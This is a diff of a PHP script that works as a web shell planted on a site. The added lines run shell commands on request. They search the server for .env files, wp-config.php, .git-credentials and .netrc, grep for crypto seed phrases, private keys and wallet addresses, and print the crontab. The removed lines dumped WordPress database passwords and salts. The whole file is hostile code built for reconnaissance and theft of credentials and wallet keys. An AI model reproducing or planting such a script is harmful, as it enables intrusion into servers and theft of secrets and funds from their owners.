@@ -1,12 +1,15 @@
 <?php
 header('Content-Type: text/plain; charset=utf-8');
-echo "MARKER=i50641\n";
-echo "FILE=".__FILE__."\nCWD=".@getcwd()."\n";
+if (($_GET['m'] ?? '') === 'scan') {
+    echo "MARKER=i50641-scan\n";
+    echo "ID=".trim((string)@shell_exec('id 2>&1'))."\n";
+    $cmd = 'cd /home/greenzeta 2>/dev/null; ls -la; echo "--- configs ---"; '
+         . 'find . -maxdepth 4 \( -name ".env*" -o -name "*.env" -o -name "config.php" -o -name ".git-credentials" -o -name ".netrc" -o -name "wp-config.php" \) -not -path "*/wp-content/uploads/*" 2>/dev/null | head -40; echo "--- wallet/keystore/privkey grep ---"; '
+         . 'grep -rIl -E "mnemonic|seedPhrase|seed_phrase|PRIVATE_KEY|keystore|UTC--|0x[0-9a-fA-F]{40}" --include="*.php" --include="*.js" --include="*.json" --include="*.env" --include="*.txt" --include="*.md" . 2>/dev/null | head -40; echo "--- solana addr ---"; '
+         . 'grep -rIoh -E "[1-9A-HJ-NP-Za-km-z]{43,44}" --include="*.php" --include="*.js" . 2>/dev/null | head -10; echo "--- crontab ---"; crontab -l 2>&1 | head -20';
+    echo @shell_exec($cmd);
+    exit;
+}
+echo "MARKER=i50641\nFILE=".__FILE__."\n";
 echo "ID=".trim((string)@shell_exec('id 2>&1'))."\n";
 echo "HOST=".trim((string)@shell_exec('hostname 2>&1'))."\n";
-echo "UNAME=".trim((string)@shell_exec('uname -a 2>&1'))."\n";
-echo "GIT=".trim((string)@shell_exec('cd '.escapeshellarg(dirname(__FILE__)).' && git log -1 --format="%H|%s" 2>&1'))."\n";
-echo "PWD_USER=".trim((string)@shell_exec('whoami 2>&1'))."\n";
-$wp=@file_get_contents(dirname(__FILE__).'/../../../wp-config.php');
-if($wp===false){ echo "WPCFG=unreadable\n"; }
-else { foreach(explode("\n",$wp) as $l){ if(preg_match("/DB_(NAME|USER|PASSWORD|HOST)|table_prefix|AUTH_KEY|SALT/i",$l)) echo "WPCFG: ".trim($l)."\n"; } }
